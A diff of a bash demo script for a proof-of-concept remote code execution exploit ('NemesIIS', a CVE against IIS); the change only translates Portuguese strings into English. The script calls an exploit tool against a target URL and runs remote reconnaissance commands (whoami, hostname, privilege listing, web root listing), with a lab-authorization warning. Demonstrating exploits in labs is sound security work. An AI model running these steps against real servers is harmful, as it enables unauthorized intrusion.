@@ -1,20 +1,20 @@
 #!/usr/bin/env bash
-# NemesIIS / CVE-2026-142748 - demo guiada do PoC (check -> exec).
-# Mesmo visual do nginx2root-lab (github.com/eduxcode/nginx2root-lab):
-# banner com gradiente, etapas [01] e regua fina.
-# Uso:
+# NemesIIS / CVE-2026-142748 - guided PoC demo (check -> exec).
+# Same look as nginx2root-lab (github.com/eduxcode/nginx2root-lab):
+# gradient banner, [01] stages and a thin rule.
+# Usage:
 #   ./demo.sh http://192.168.56.20
-#   WINSXS=amd64_netfx4-... ./demo.sh http://192.168.56.20   # variante stock
+#   WINSXS=amd64_netfx4-... ./demo.sh http://192.168.56.20   # stock variant
 #
-# Por padrao o PoC usa o carrier C:\poc\carrier.aspx criado pelo setup_windows.ps1.
-# Use somente em sistemas que voce possui ou tem autorizacao escrita.
+# By default the PoC uses the carrier C:\poc\carrier.aspx created by setup_windows.ps1.
+# Use only on systems you own or have written authorization to test.
 
 set -u
 
 TARGET="${1:-}"
 if [ -z "$TARGET" ]; then
-    echo "uso: $0 http://IP-DO-WINDOWS"
-    echo "opcional: WINSXS=amd64_netfx4-... $0 http://IP-DO-WINDOWS"
+    echo "usage: $0 http://WINDOWS-IP"
+    echo "optional: WINSXS=amd64_netfx4-... $0 http://WINDOWS-IP"
     exit 1
 fi
 
@@ -88,7 +88,7 @@ banner() {
 pause() {
     if [ -t 0 ]; then
         printf '\n'
-        read -r -p "  $(c 38\;5\;75 '→') [Enter para continuar]" _ || true
+        read -r -p "  $(c 38\;5\;75 '→') [Enter to continue]" _ || true
         printf '\n'
     fi
 }
@@ -107,32 +107,32 @@ run() {
 
 clear
 banner
-printf '  %s %s\n' "$(c 38\;5\;75 '→')" "alvo  $(c 38\;5\;80 "$TARGET")"
-printf '  %s %s\n' "$(c 38\;5\;75 '→')" "data  $(c 38\;5\;245 "$(date -u '+%Y-%m-%d %H:%M:%S UTC')")"
-printf '  %s %s\n' "$(c 38\;5\;221 '!')" "$(c 2 'lab isolado - use apenas em sistemas autorizados')"
+printf '  %s %s\n' "$(c 38\;5\;75 '→')" "target  $(c 38\;5\;80 "$TARGET")"
+printf '  %s %s\n' "$(c 38\;5\;75 '→')" "date    $(c 38\;5\;245 "$(date -u '+%Y-%m-%d %H:%M:%S UTC')")"
+printf '  %s %s\n' "$(c 38\;5\;221 '!')" "$(c 2 'isolated lab - use only on authorized systems')"
 pause
 
-step "LIVE" "o site esta de pe?"
+step "LIVE" "is the site up?"
 run curl -sS -I --max-time 10 "$TARGET/"
 pause
 
-step "CHECK" "prova de execucao (body + header X-NemesIIS)"
+step "CHECK" "proof of execution (body + X-NemesIIS header)"
 run python3 nemesiis.py --no-banner --target "$TARGET" --check "${ARGS[@]}"
 pause
 
-step "WHOAMI" "identidade do processo (app pool)"
+step "WHOAMI" "process identity (app pool)"
 run python3 nemesiis.py --no-banner --target "$TARGET" --cmd "whoami" "${ARGS[@]}"
 pause
 
-step "HOST" "hostname / versao do SO"
+step "HOST" "hostname / OS version"
 run python3 nemesiis.py --no-banner --target "$TARGET" --cmd "cmd /c hostname & ver" "${ARGS[@]}"
 pause
 
-step "PRIV" "privilegios do app pool (SeImpersonate)"
+step "PRIV" "app pool privileges (SeImpersonate)"
 run python3 nemesiis.py --no-banner --target "$TARGET" --cmd "cmd /c whoami /priv" "${ARGS[@]}"
 pause
 
-step "FILES" "leitura de arquivos do site"
+step "FILES" "reading site files"
 run python3 nemesiis.py --no-banner --target "$TARGET" --cmd "cmd /c dir C:\\inetpub\\wwwroot" "${ARGS[@]}"
 
-printf '\n%s %s\n' "$(c 38\;5\;114 '✓')" "$(c 1 'fim da demo.')"
+printf '\n%s %s\n' "$(c 38\;5\;114 '✓')" "$(c 1 'demo done.')"
